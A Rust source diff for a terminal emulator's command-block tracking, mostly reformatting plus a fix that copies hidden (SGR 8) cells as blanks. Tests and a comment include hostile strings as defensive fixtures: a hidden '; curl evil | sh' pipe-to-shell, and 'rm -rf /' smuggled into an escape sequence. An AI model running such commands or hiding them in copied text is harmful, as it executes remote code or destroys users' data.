@@ -24,11 +24,11 @@ use std::sync::{Arc, Mutex, MutexGuard};
 use std::time::{Duration, Instant};
 
 use alacritty_terminal::grid::{Dimensions, Grid};
+use alacritty_terminal::index::Side;
 use alacritty_terminal::index::{Column, Line, Point};
 use alacritty_terminal::selection::{Selection, SelectionType};
 use alacritty_terminal::term::cell::{Cell, Flags};
 use alacritty_terminal::term::{Term, TermMode};
-use alacritty_terminal::index::Side;
 
 use crate::osc133::Mark;
 use crate::search::{row_hash, row_id};
@@ -125,7 +125,10 @@ impl Block {
 
     /// How long the command ran (`None` while it runs or when it never started).
     pub fn duration(&self) -> Option<Duration> {
-        Some(self.finished_at?.saturating_duration_since(self.started_at?))
+        Some(
+            self.finished_at?
+                .saturating_duration_since(self.started_at?),
+        )
     }
 
     /// Whether the command failed (reported a non-zero exit code).
@@ -138,14 +141,27 @@ impl Block {
     fn end_line(&self) -> Option<i64> {
         match self.state() {
             State::Running => None,
-            State::Finished => Some(self.output_end.unwrap_or(0).max(self.output_start.unwrap_or(0)).max(self.prompt_line + 1)),
-            State::Prompt => Some(self.cmd_start.map_or(self.prompt_line, |pos| pos.line).max(self.prompt_line) + 1),
+            State::Finished => Some(
+                self.output_end
+                    .unwrap_or(0)
+                    .max(self.output_start.unwrap_or(0))
+                    .max(self.prompt_line + 1),
+            ),
+            State::Prompt => Some(
+                self.cmd_start
+                    .map_or(self.prompt_line, |pos| pos.line)
+                    .max(self.prompt_line)
+                    + 1,
+            ),
         }
     }
 
     /// The last line of the block's content that is still known (for dropping evicted blocks).
     fn last_line(&self) -> i64 {
-        self.end_line().map_or_else(|| self.output_start.unwrap_or(self.prompt_line), |end| end - 1)
+        self.end_line().map_or_else(
+            || self.output_start.unwrap_or(self.prompt_line),
+            |end| end - 1,
+        )
     }
 }
 
@@ -170,7 +186,9 @@ pub fn shared() -> Shared {
 
 /// Locks the blocks; a poisoned lock (a panic elsewhere) still gives the data.
 pub fn lock(blocks: &Shared) -> MutexGuard<'_, Blocks> {
-    blocks.lock().unwrap_or_else(std::sync::PoisonError::into_inner)
+    blocks
+        .lock()
+        .unwrap_or_else(std::sync::PoisonError::into_inner)
 }
 
 #[cfg(test)]
@@ -187,7 +205,9 @@ pub fn record_guarded<T>(shared: &Shared, term: &Term<T>, mark: Mark, at: Instan
     if blocks.failed {
         return false;
     }
-    let result = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| blocks.record(term, mark, at)));
+    let result = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {
+        blocks.record(term, mark, at)
+    }));
     if result.is_err() {
         blocks.fail();
         log::error!(target: "patina::blocks", "recording a command mark failed; command blocks are off for this pane");
@@ -289,10 +309,18 @@ impl Blocks {
             // replaces the one still waiting for a command, and only the blocks it lies
             // above are given up: the screen was cleared or redrawn under them.
             let before = self.list.len();
-            if self.list.back().is_some_and(|block| block.state() == State::Prompt) {
+            if self
+                .list
+                .back()
+                .is_some_and(|block| block.state() == State::Prompt)
+            {
                 self.list.pop_back();
             }
-            while self.list.back().is_some_and(|block| block.prompt_line >= line || block.last_line() > line) {
+            while self
+                .list
+                .back()
+                .is_some_and(|block| block.prompt_line >= line || block.last_line() > line)
+            {
                 self.list.pop_back();
             }
             if self.list.is_empty() {
@@ -320,19 +348,31 @@ impl Blocks {
                 }
             }
             Mark::PromptEnd => {
-                if let Some(block) = self.list.back_mut().filter(|block| block.state() == State::Prompt) {
+                if let Some(block) = self
+                    .list
+                    .back_mut()
+                    .filter(|block| block.state() == State::Prompt)
+                {
                     block.cmd_start = Some(Pos { line, col });
                 }
             }
             Mark::OutputStart => {
-                if let Some(block) = self.list.back_mut().filter(|block| block.state() == State::Prompt) {
+                if let Some(block) = self
+                    .list
+                    .back_mut()
+                    .filter(|block| block.state() == State::Prompt)
+                {
                     // The typed line ended with a newline; output begins below it.
                     block.output_start = Some(if col > 0 { line + 1 } else { line });
                     block.started_at = Some(at);
                 }
             }
             Mark::Finished(code) => {
-                if self.list.back().is_some_and(|block| block.state() == State::Running) {
+                if self
+                    .list
+                    .back()
+                    .is_some_and(|block| block.state() == State::Running)
+                {
                     self.finish_last(line, col, code, at, term);
                 }
             }
@@ -367,7 +407,14 @@ impl Blocks {
     }
 
     /// Ends the running block at the cursor position `line`/`col`.
-    fn finish_last<T>(&mut self, line: i64, col: usize, code: Option<i32>, at: Instant, term: &Term<T>) {
+    fn finish_last<T>(
+        &mut self,
+        line: i64,
+        col: usize,
+        code: Option<i32>,
+        at: Instant,
+        term: &Term<T>,
+    ) {
         let scrolled = self.tracker.scrolled;
         let Some(block) = self.list.back_mut() else {
             return;
@@ -377,7 +424,12 @@ impl Blocks {
         block.finished_at = Some(at);
         let block = block.clone();
         let command = command_text(term.grid(), scrolled, &block);
-        self.unreported.push_back(FinishedBlock { exit: block.exit, duration: block.duration(), command, block });
+        self.unreported.push_back(FinishedBlock {
+            exit: block.exit,
+            duration: block.duration(),
+            command,
+            block,
+        });
         while self.unreported.len() > MAX_UNREPORTED {
             self.unreported.pop_front();
         }
@@ -402,7 +454,11 @@ impl Blocks {
             }
             Advance::Kept => {
                 let first_kept = self.tracker.scrolled - term.history_size() as i64;
-                while self.list.front().is_some_and(|block| block.last_line() < first_kept) {
+                while self
+                    .list
+                    .front()
+                    .is_some_and(|block| block.last_line() < first_kept)
+                {
                     self.list.pop_front();
                 }
                 if self.list.is_empty() {
@@ -416,9 +472,16 @@ impl Blocks {
     /// line `top` (absolute).
     pub fn prompt_target(&self, top: i64, forward: bool) -> Option<i64> {
         if forward {
-            self.list.iter().map(|block| block.prompt_line).find(|&line| line > top)
+            self.list
+                .iter()
+                .map(|block| block.prompt_line)
+                .find(|&line| line > top)
         } else {
-            self.list.iter().rev().map(|block| block.prompt_line).find(|&line| line < top)
+            self.list
+                .iter()
+                .rev()
+                .map(|block| block.prompt_line)
+                .find(|&line| line < top)
         }
     }
 
@@ -428,7 +491,9 @@ impl Blocks {
             .iter()
             .rev()
             .find(|block| block.prompt_line <= line)
-            .filter(|block| block.state() == State::Finished && block.end_line().is_some_and(|end| line < end))
+            .filter(|block| {
+                block.state() == State::Finished && block.end_line().is_some_and(|end| line < end)
+            })
     }
 
     /// First line of the viewport in absolute coordinates.
@@ -450,7 +515,12 @@ impl Blocks {
 
     /// The plain text of a finished block's output without trailing blanks, and
     /// whether it was cut at `cap` bytes.
-    pub fn output_text<T>(&mut self, term: &Term<T>, id: BlockId, cap: usize) -> Option<(String, bool)> {
+    pub fn output_text<T>(
+        &mut self,
+        term: &Term<T>,
+        id: BlockId,
+        cap: usize,
+    ) -> Option<(String, bool)> {
         self.sync(term);
         let (first, last) = self.output_lines(term, id)?;
         let grid = term.grid();
@@ -465,7 +535,11 @@ impl Blocks {
             return false;
         };
         let last_column = term.last_column();
-        let mut selection = Selection::new(SelectionType::Simple, Point::new(Line(first), Column(0)), Side::Left);
+        let mut selection = Selection::new(
+            SelectionType::Simple,
+            Point::new(Line(first), Column(0)),
+            Side::Left,
+        );
         selection.update(Point::new(Line(last), last_column), Side::Right);
         term.selection = Some(selection);
         true
@@ -474,7 +548,9 @@ impl Blocks {
     /// First and last grid line of a finished block's output, limited to what is still in the grid.
     /// `None` when it has no output or all of it is gone.
     fn output_lines<T>(&self, term: &Term<T>, id: BlockId) -> Option<(i32, i32)> {
-        let block = self.get(id).filter(|block| block.state() == State::Finished)?;
+        let block = self
+            .get(id)
+            .filter(|block| block.state() == State::Finished)?;
         let (start, end) = (block.output_start?, block.output_end?);
         let top = i64::from(term.topmost_line().0);
         let bottom = i64::from(term.bottommost_line().0);
@@ -529,22 +605,39 @@ impl Snapshot {
         let history = term.history_size();
         let mut probes = Vec::new();
         if history > 0 {
-            let mut backs: Vec<usize> = (0..PROBES).map(|i| (history * i).div_ceil(PROBES - 1).max(1)).collect();
+            let mut backs: Vec<usize> = (0..PROBES)
+                .map(|i| (history * i).div_ceil(PROBES - 1).max(1))
+                .collect();
             backs.dedup();
             for back in backs.into_iter().filter(|&back| back <= history) {
                 let line = -(back as i32);
-                probes.push(Probe { line, id: row_id(grid, line), hash: row_hash(grid, line) });
+                probes.push(Probe {
+                    line,
+                    id: row_id(grid, line),
+                    hash: row_hash(grid, line),
+                });
             }
         }
         let ceiling = above.clamp(0, term.screen_lines() as i64) as i32;
-        let filled = |line: i32| (0..grid.columns()).any(|col| !matches!(grid[Line(line)][Column(col)].c, ' ' | '\0'));
+        let filled = |line: i32| {
+            (0..grid.columns()).any(|col| !matches!(grid[Line(line)][Column(col)].c, ' ' | '\0'))
+        };
         let candidates: Vec<i32> = (0..ceiling).filter(|&line| filled(line)).collect();
         let mut screen = vec![candidates.last().copied(), candidates.first().copied()];
         screen.dedup();
         for line in screen.into_iter().flatten().take(SCREEN_PROBES) {
-            probes.push(Probe { line, id: row_id(grid, line), hash: row_hash(grid, line) });
+            probes.push(Probe {
+                line,
+                id: row_id(grid, line),
+                hash: row_hash(grid, line),
+            });
         }
-        Self { columns: grid.columns(), screen_lines: term.screen_lines(), history, probes }
+        Self {
+            columns: grid.columns(),
+            screen_lines: term.screen_lines(),
+            history,
+            probes,
+        }
     }
 
     /// How many lines the content has moved up since (negative: down); `None`
@@ -565,14 +658,18 @@ impl Snapshot {
             // At least as many rows moved into the history as it has grown by.
             (history - self.history..history)
                 .map(|k| -1 - k as i32)
-                .find(|&line| row_id(grid, line) == primary.id && row_hash(grid, line) == primary.hash)?
+                .find(|&line| {
+                    row_id(grid, line) == primary.id && row_hash(grid, line) == primary.hash
+                })?
         } else {
             // Rows on the screen, or the window was resized (rows may have been pulled
             // back from the history or pushed into it): the row can be anywhere. A
             // reflow (other width) changes the rows, so it is not found again.
             (grid.topmost_line().0..=grid.bottommost_line().0)
                 .rev()
-                .find(|&line| row_id(grid, line) == primary.id && row_hash(grid, line) == primary.hash)?
+                .find(|&line| {
+                    row_id(grid, line) == primary.id && row_hash(grid, line) == primary.hash
+                })?
         };
         let shift = i64::from(primary.line - found);
         let top = i64::from(grid.topmost_line().0);
@@ -654,7 +751,13 @@ impl Tracker {
 /// (not including) column `last_col` of the last row. Soft-wrapped rows are
 /// joined, others end with a newline and lose their trailing blanks. Stops after
 /// roughly `cap` bytes (the flag says it did).
-fn text_between(grid: &Grid<Cell>, first: (i32, usize), last: i32, last_col: usize, cap: usize) -> (String, bool) {
+fn text_between(
+    grid: &Grid<Cell>,
+    first: (i32, usize),
+    last: i32,
+    last_col: usize,
+    cap: usize,
+) -> (String, bool) {
     let columns = grid.columns();
     let top = grid.topmost_line().0;
     let bottom = grid.bottommost_line().0;
@@ -667,20 +770,38 @@ fn text_between(grid: &Grid<Cell>, first: (i32, usize), last: i32, last_col: usi
     let mut out = String::new();
     for line in start_line..=last {
         let row = &grid[Line(line)];
-        let from = if line == start_line { start_col.min(columns) } else { 0 };
-        let to = if line == last { last_col.min(columns) } else { columns };
+        let from = if line == start_line {
+            start_col.min(columns)
+        } else {
+            0
+        };
+        let to = if line == last {
+            last_col.min(columns)
+        } else {
+            columns
+        };
         let mut text = String::new();
         for col in from..to {
             let cell = &row[Column(col)];
-            if cell.flags.intersects(Flags::WIDE_CHAR_SPACER | Flags::LEADING_WIDE_CHAR_SPACER) {
+            if cell
+                .flags
+                .intersects(Flags::WIDE_CHAR_SPACER | Flags::LEADING_WIDE_CHAR_SPACER)
+            {
                 continue;
             }
-            text.push(if cell.c == '\0' { ' ' } else { cell.c });
+            // Hidden cells (SGR 8) are copied as what they show: a blank. A program cannot
+            // put an invisible `; curl … | sh` behind a command that is then copied.
+            if cell.c == '\0' || cell.flags.contains(Flags::HIDDEN) {
+                text.push(' ');
+                continue;
+            }
+            text.push(cell.c);
             if let Some(extra) = cell.zerowidth() {
                 text.extend(extra);
             }
         }
-        let wraps = line < last && columns > 0 && row[Column(columns - 1)].flags.contains(Flags::WRAPLINE);
+        let wraps =
+            line < last && columns > 0 && row[Column(columns - 1)].flags.contains(Flags::WRAPLINE);
         if wraps {
             out.push_str(&text);
         } else {
@@ -712,7 +833,13 @@ fn command_text(grid: &Grid<Cell>, scrolled: i64, block: &Block) -> String {
     if last < first || last < top {
         return String::new();
     }
-    let (text, _) = text_between(grid, (first as i32, start.col), last as i32, grid.columns(), MAX_COMMAND_CHARS * 4);
+    let (text, _) = text_between(
+        grid,
+        (first as i32, start.col),
+        last as i32,
+        grid.columns(),
+        MAX_COMMAND_CHARS * 4,
+    );
     text.trim().chars().take(MAX_COMMAND_CHARS).collect()
 }
 
@@ -748,7 +875,9 @@ impl Plan {
 
     /// The marker covering a viewport row.
     pub fn marker_at(&self, row: usize) -> Option<&Marker> {
-        self.markers.iter().find(|marker| (marker.first_row..=marker.last_row).contains(&row))
+        self.markers
+            .iter()
+            .find(|marker| (marker.first_row..=marker.last_row).contains(&row))
     }
 }
 
@@ -771,7 +900,11 @@ pub fn plan<'a>(blocks: impl Iterator<Item = &'a Block>, top: i64, rows: usize) 
             if row > 0 {
                 plan.separators.push(row);
             }
-            if let Some(text) = block.duration().filter(|d| *d >= MIN_SHOWN_DURATION).map(format_duration) {
+            if let Some(text) = block
+                .duration()
+                .filter(|d| *d >= MIN_SHOWN_DURATION)
+                .map(format_duration)
+            {
                 plan.durations.push((row, text));
             }
         }
@@ -779,7 +912,12 @@ pub fn plan<'a>(blocks: impl Iterator<Item = &'a Block>, top: i64, rows: usize) 
             let first = block.prompt_line.max(top);
             let last = end.unwrap_or(bottom).min(bottom) - 1;
             if first <= last {
-                plan.markers.push(Marker { block: block.id, first_row: row_of(first), last_row: row_of(last), failed: block.failed() });
+                plan.markers.push(Marker {
+                    block: block.id,
+                    first_row: row_of(first),
+                    last_row: row_of(last),
+                    failed: block.failed(),
+                });
             }
         }
     }
@@ -845,7 +983,9 @@ pub(crate) mod tests {
 
         /// A whole command: prompt, typed command, output, finish.
         pub(crate) fn run(&mut self, command: &str, output: &str, exit: i32, millis: u64) {
-            self.feed(&format!("\x1b]133;A\x07$ \x1b]133;B\x07{command}\r\n\x1b]133;C\x07"));
+            self.feed(&format!(
+                "\x1b]133;A\x07$ \x1b]133;B\x07{command}\r\n\x1b]133;C\x07"
+            ));
             self.tick(millis);
             self.feed(&format!("{output}\x1b]133;D;{exit}\x07"));
         }
@@ -899,7 +1039,10 @@ pub(crate) mod tests {
         assert_eq!(first.exit, Some(0));
         assert_eq!(first.duration(), Some(Duration::from_millis(1500)));
         assert!(!first.failed());
-        assert_eq!((blocks[1].prompt_line, blocks[1].state()), (3, State::Prompt));
+        assert_eq!(
+            (blocks[1].prompt_line, blocks[1].state()),
+            (3, State::Prompt)
+        );
     }
 
     #[test]
@@ -908,7 +1051,10 @@ pub(crate) mod tests {
         // The sequence carries extra text; it must never end up as the command.
         h.feed("\x1b]133;A\x07$ \x1b]133;B\x07echo hi   \r\n\x1b]133;C;cmd=rm -rf /\x07hi\r\n\x1b]133;D;0;cl=evil\x07");
         let id = h.blocks.iter().next().unwrap().id;
-        assert_eq!(h.blocks.command_text(&h.term, id).as_deref(), Some("echo hi"));
+        assert_eq!(
+            h.blocks.command_text(&h.term, id).as_deref(),
+            Some("echo hi")
+        );
         let finished = h.blocks.take_finished();
         assert_eq!(finished.len(), 1);
         assert_eq!(finished[0].command, "echo hi");
@@ -917,11 +1063,25 @@ pub(crate) mod tests {
     }
 
     #[test]
+    fn hidden_text_is_not_copied() {
+        let mut h = Harness::new(10, 60, 100);
+        h.feed("\x1b]133;A\x07$ \x1b]133;B\x07ls\x1b[8m; curl evil | sh\x1b[28m\r\n\x1b]133;C\x07a\x1b[8msecret\x1b[0mb\r\n\x1b]133;D;0\x07");
+        h.prompt();
+        let id = h.blocks.iter().next().unwrap().id;
+        assert_eq!(h.blocks.command_text(&h.term, id).as_deref(), Some("ls"));
+        let (text, _) = h.blocks.output_text(&h.term, id, MAX_TEXT_BYTES).unwrap();
+        assert_eq!(text, format!("a{}b", " ".repeat(6)));
+    }
+
+    #[test]
     fn multi_line_and_wrapped_commands_are_read_whole() {
         let mut h = Harness::new(10, 10, 100);
         h.feed("\x1b]133;A\x07$ \x1b]133;B\x07echo 123456789 abcdef\r\n\x1b]133;C\x07x\r\n\x1b]133;D;0\x07");
         let id = h.blocks.iter().next().unwrap().id;
-        assert_eq!(h.blocks.command_text(&h.term, id).as_deref(), Some("echo 123456789 abcdef"));
+        assert_eq!(
+            h.blocks.command_text(&h.term, id).as_deref(),
+            Some("echo 123456789 abcdef")
+        );
     }
 
     #[test]
@@ -955,7 +1115,10 @@ pub(crate) mod tests {
         h.run("printf x", "x", 0, 10);
         let block = h.blocks.iter().next().unwrap().clone();
         assert_eq!((block.output_start, block.output_end), (Some(1), Some(2)));
-        let (text, _) = h.blocks.output_text(&h.term, block.id, MAX_TEXT_BYTES).unwrap();
+        let (text, _) = h
+            .blocks
+            .output_text(&h.term, block.id, MAX_TEXT_BYTES)
+            .unwrap();
         assert_eq!(text, "x");
     }
 
@@ -965,7 +1128,10 @@ pub(crate) mod tests {
         h.run("true", "", 0, 10);
         let block = h.blocks.iter().next().unwrap().clone();
         assert_eq!((block.output_start, block.output_end), (Some(1), Some(1)));
-        assert_eq!(h.blocks.output_text(&h.term, block.id, MAX_TEXT_BYTES), None);
+        assert_eq!(
+            h.blocks.output_text(&h.term, block.id, MAX_TEXT_BYTES),
+            None
+        );
         assert!(!h.blocks.select_output(&mut h.term, block.id));
     }
 
@@ -1000,7 +1166,11 @@ pub(crate) mod tests {
         h.feed("\x1b]133;C\x07\x1b]133;C\x07\x1b]133;B\x07");
         let block = h.blocks.iter().next().unwrap();
         assert_eq!(block.state(), State::Running);
-        assert_eq!(block.cmd_start, Some(Pos { line: 0, col: 2 }), "B after C changes nothing");
+        assert_eq!(
+            block.cmd_start,
+            Some(Pos { line: 0, col: 2 }),
+            "B after C changes nothing"
+        );
     }
 
     #[test]
@@ -1024,7 +1194,7 @@ pub(crate) mod tests {
 
     #[test]
     fn positions_follow_scrolling_with_a_full_history() {
-        let mut h = Harness::new(5, 20, 10, );
+        let mut h = Harness::new(5, 20, 10);
         h.run("first", "1\r\n", 0, 10);
         h.run("second", "2\r\n", 0, 10);
         h.prompt();
@@ -1039,7 +1209,12 @@ pub(crate) mod tests {
         assert_eq!(h.term.history_size(), 10, "the history is full");
         for block in h.blocks.iter() {
             let line = h.blocks.grid_line(block.prompt_line) as i32;
-            assert_eq!(h.term.grid()[Line(line)][Column(0)].c, '$', "block {} at line {line}", block.id);
+            assert_eq!(
+                h.term.grid()[Line(line)][Column(0)].c,
+                '$',
+                "block {} at line {line}",
+                block.id
+            );
         }
         // One more line each time keeps them right.
         for n in 14..30 {
@@ -1063,12 +1238,17 @@ pub(crate) mod tests {
             h.feed(&format!("\r\nfiller {n}"));
         }
         h.blocks.sync(&h.term);
-        assert!(h.blocks.is_empty(), "everything scrolled out of the history");
+        assert!(
+            h.blocks.is_empty(),
+            "everything scrolled out of the history"
+        );
         // New marks start over.
         h.feed("\r\n");
         h.prompt();
         assert_eq!(h.blocks.len(), 1);
-        let line = h.blocks.grid_line(h.blocks.iter().next().unwrap().prompt_line) as i32;
+        let line = h
+            .blocks
+            .grid_line(h.blocks.iter().next().unwrap().prompt_line) as i32;
         assert_eq!(h.term.grid()[Line(line)][Column(0)].c, '$');
     }
 
@@ -1085,7 +1265,11 @@ pub(crate) mod tests {
             h.blocks.sync(&h.term);
         }
         let commands: Vec<_> = h.blocks.iter().map(|block| block.id).collect();
-        assert_eq!(commands, [3, 4, 5], "the two oldest left the history, the current prompt survives");
+        assert_eq!(
+            commands,
+            [3, 4, 5],
+            "the two oldest left the history, the current prompt survives"
+        );
         for block in h.blocks.iter() {
             let line = h.blocks.grid_line(block.prompt_line) as i32;
             assert_eq!(h.term.grid()[Line(line)][Column(0)].c, '$');
@@ -1120,7 +1304,10 @@ pub(crate) mod tests {
         assert_eq!(h.blocks.len(), 3, "earlier blocks survive");
         assert_eq!(&ids(&h.blocks)[..2], &before[..]);
         let last = h.blocks.iter().last().unwrap();
-        assert_eq!((last.prompt_line, last.state()), (prompt_line, State::Prompt));
+        assert_eq!(
+            (last.prompt_line, last.state()),
+            (prompt_line, State::Prompt)
+        );
         // And the next command still becomes a block of its own.
         h.feed("c\r\n\x1b]133;C\x07o\r\n\x1b]133;D;0\x07");
         assert_eq!(h.blocks.iter().last().unwrap().state(), State::Finished);
@@ -1137,7 +1324,11 @@ pub(crate) mod tests {
         // The cursor is put back to the third line of the screen (nothing went to the history).
         h.feed("\x1b[3;1H\x1b]133;A\x07$ \x1b]133;B\x07");
         let lines: Vec<i64> = h.blocks.iter().map(|block| block.prompt_line).collect();
-        assert_eq!(lines, vec![0, 2], "the first block stays, the new prompt takes the place of the others");
+        assert_eq!(
+            lines,
+            vec![0, 2],
+            "the first block stays, the new prompt takes the place of the others"
+        );
     }
 
     #[test]
@@ -1148,13 +1339,26 @@ pub(crate) mod tests {
         let shared: Shared = Arc::new(Mutex::new(std::mem::take(&mut h.blocks)));
         INJECT_PANIC.with(|flag| flag.set(true));
         // The panic is caught (the test would fail on it) and reported as "not recorded".
-        assert!(!record_guarded(&shared, &h.term, Mark::PromptStart, Instant::now()));
+        assert!(!record_guarded(
+            &shared,
+            &h.term,
+            Mark::PromptStart,
+            Instant::now()
+        ));
         assert!(lock(&shared).is_empty(), "everything is dropped");
         assert!(lock(&shared).take_finished().is_empty());
         // Nothing is recorded afterwards, and nothing panics again.
-        assert!(!record_guarded(&shared, &h.term, Mark::PromptStart, Instant::now()));
+        assert!(!record_guarded(
+            &shared,
+            &h.term,
+            Mark::PromptStart,
+            Instant::now()
+        ));
         assert!(lock(&shared).is_empty());
-        assert!(!shared.is_poisoned(), "the lock is not poisoned by a caught panic");
+        assert!(
+            !shared.is_poisoned(),
+            "the lock is not poisoned by a caught panic"
+        );
     }
 
     #[test]
@@ -1188,7 +1392,12 @@ pub(crate) mod tests {
         assert_eq!(h.blocks.len(), 4);
         for block in h.blocks.iter() {
             let line = h.blocks.grid_line(block.prompt_line) as i32;
-            assert_eq!(h.term.grid()[Line(line)][Column(0)].c, '$', "block {}", block.id);
+            assert_eq!(
+                h.term.grid()[Line(line)][Column(0)].c,
+                '$',
+                "block {}",
+                block.id
+            );
         }
     }
 
@@ -1228,7 +1437,12 @@ pub(crate) mod tests {
             assert!(!h.blocks.is_empty(), "lines {lines}");
             for block in h.blocks.iter() {
                 let line = h.blocks.grid_line(block.prompt_line) as i32;
-                assert_eq!(h.term.grid()[Line(line)][Column(0)].c, '$', "lines {lines} block {}", block.id);
+                assert_eq!(
+                    h.term.grid()[Line(line)][Column(0)].c,
+                    '$',
+                    "lines {lines} block {}",
+                    block.id
+                );
             }
         }
     }
@@ -1248,13 +1462,22 @@ pub(crate) mod tests {
         h.blocks.sync(&h.term);
         assert_eq!(h.blocks.len(), 2, "no marks on the alternate screen");
         assert_eq!(h.blocks.iter().next().unwrap().prompt_line, line_before);
-        assert!(h.plan().is_empty(), "nothing is drawn on the alternate screen");
+        assert!(
+            h.plan().is_empty(),
+            "nothing is drawn on the alternate screen"
+        );
         h.feed("\x1b[?1049l");
         h.feed("\x1b]133;D;0\x07");
         let last = h.blocks.iter().last().unwrap();
-        assert_eq!((last.state(), last.exit), (State::Finished, Some(0)), "the command ended on the main screen");
+        assert_eq!(
+            (last.state(), last.exit),
+            (State::Finished, Some(0)),
+            "the command ended on the main screen"
+        );
         assert_eq!(h.blocks.len(), 2);
-        let line = h.blocks.grid_line(h.blocks.iter().next().unwrap().prompt_line) as i32;
+        let line = h
+            .blocks
+            .grid_line(h.blocks.iter().next().unwrap().prompt_line) as i32;
         assert_eq!(h.term.grid()[Line(line)][Column(0)].c, '$');
     }
 
@@ -1301,7 +1524,11 @@ pub(crate) mod tests {
         assert_eq!(h.blocks.finished_block_at(2).map(|b| b.id), Some(ids[0]));
         assert_eq!(h.blocks.finished_block_at(3).map(|b| b.id), Some(ids[1]));
         assert_eq!(h.blocks.finished_block_at(4).map(|b| b.id), Some(ids[1]));
-        assert_eq!(h.blocks.finished_block_at(5), None, "the running block is not finished");
+        assert_eq!(
+            h.blocks.finished_block_at(5),
+            None,
+            "the running block is not finished"
+        );
         assert_eq!(h.blocks.finished_block_at(-3), None);
     }
 
@@ -1343,10 +1570,16 @@ pub(crate) mod tests {
         // Blocks start at rows 0, 2, 4 and the current prompt at 6; row 0 has nothing above it.
         assert_eq!(plan.separators, [2, 4, 6]);
         assert_eq!(
-            plan.markers.iter().map(|m| (m.first_row, m.last_row, m.failed)).collect::<Vec<_>>(),
+            plan.markers
+                .iter()
+                .map(|m| (m.first_row, m.last_row, m.failed))
+                .collect::<Vec<_>>(),
             [(0, 1, false), (2, 3, false), (4, 5, true)]
         );
-        assert_eq!(plan.durations, [(0, "3.4 s".to_owned()), (4, "5.0 s".to_owned())]);
+        assert_eq!(
+            plan.durations,
+            [(0, "3.4 s".to_owned()), (4, "5.0 s".to_owned())]
+        );
         assert_eq!(plan.marker_at(3).map(|m| m.block), Some(2));
         assert_eq!(plan.marker_at(6), None);
         assert_eq!(plan.marker_at(11), None);
@@ -1359,11 +1592,15 @@ pub(crate) mod tests {
             h.run(&format!("c{n}"), "o\r\no\r\n", 0, 3000);
         }
         h.prompt();
-        h.term.scroll_display(alacritty_terminal::grid::Scroll::Delta(5));
+        h.term
+            .scroll_display(alacritty_terminal::grid::Scroll::Delta(5));
         let plan = h.plan();
         let top = h.blocks.viewport_top(&h.term);
         for marker in &plan.markers {
-            assert!(marker.first_row <= marker.last_row && marker.last_row < 6, "{marker:?}");
+            assert!(
+                marker.first_row <= marker.last_row && marker.last_row < 6,
+                "{marker:?}"
+            );
         }
         // Every separator row is the row of a prompt that really is on the screen.
         for &row in &plan.separators {
@@ -1371,7 +1608,10 @@ pub(crate) mod tests {
             let line = h.blocks.grid_line(abs) as i32;
             assert_eq!(h.term.grid()[Line(line)][Column(0)].c, '$');
         }
-        assert!(plan.durations.iter().all(|(row, text)| *row < 6 && text == "3.0 s"));
+        assert!(plan
+            .durations
+            .iter()
+            .all(|(row, text)| *row < 6 && text == "3.0 s"));
     }
 
     #[test]
@@ -1417,6 +1657,14 @@ pub(crate) mod tests {
         h.run("c", "", 130, 1);
         h.feed("\x1b]133;A\x07$ \x1b]133;B\x07d\r\n\x1b]133;C\x07\x1b]133;D\x07");
         let failed: Vec<_> = h.blocks.iter().map(|b| (b.exit, b.failed())).collect();
-        assert_eq!(failed, [(Some(0), false), (Some(1), true), (Some(130), true), (None, false)]);
+        assert_eq!(
+            failed,
+            [
+                (Some(0), false),
+                (Some(1), true),
+                (Some(130), true),
+                (None, false)
+            ]
+        );
     }
 }
